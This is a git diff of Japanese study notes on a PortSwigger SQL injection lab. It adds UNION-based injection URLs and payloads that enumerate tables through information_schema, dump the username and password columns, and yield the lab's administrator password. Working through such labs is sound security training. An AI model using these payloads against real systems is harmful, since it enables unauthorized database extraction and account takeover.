@@ -218,14 +218,16 @@ MyDatabase dbo Users Password varchar
 
 #### lab
 
-リクエストのタプル数は２個。Oracleではない。
+Union Atackを駆使しながら、テーブル名、カラム名を見つけ出し、管理者のアカウントにログインできればクリアとなる。
+
+まずはこのページの、レスポンスのタプル数を確認すると２個だった。Oracleではない。
 
 information_schema.tablesをググると、table_nameというタプルがあることがわかるので、下記Union Attackでテーブル一覧を取得できる、。
 ```
 https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables--
 ```
 
-ユーザー名に関係しそうなテーブルを探すと、```27users_wbxexp```というのが怪しそうだった。
+ユーザー名に関係しそうなテーブルを探すと、```users_wbxexp```というのが怪しそうだった。
 
 このテーブルのカラム名を表示してみる。
 
@@ -239,10 +241,12 @@ password_rclrcf
 ```27users_wbxexp```テーブルに、
 ```username_ipmzug```カラムと```password_rclrcf```カラムがあることが分かった。
 
-```
-'union+select+username_ipmzug,null+from+27users_wbxexp--
-```
+このカラムに格納されているデータを表示すると、
+```administrator/1881fpa6wls6b0pbbbgk```が得られたので、ログインしてクリア。
+```-
+'union+select+username_ipmzug,password_rclrcf+from+users_wbxexp-- 
 
-https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
-
+administrator
+1881fpa6wls6b0pbbbgk
+```
 
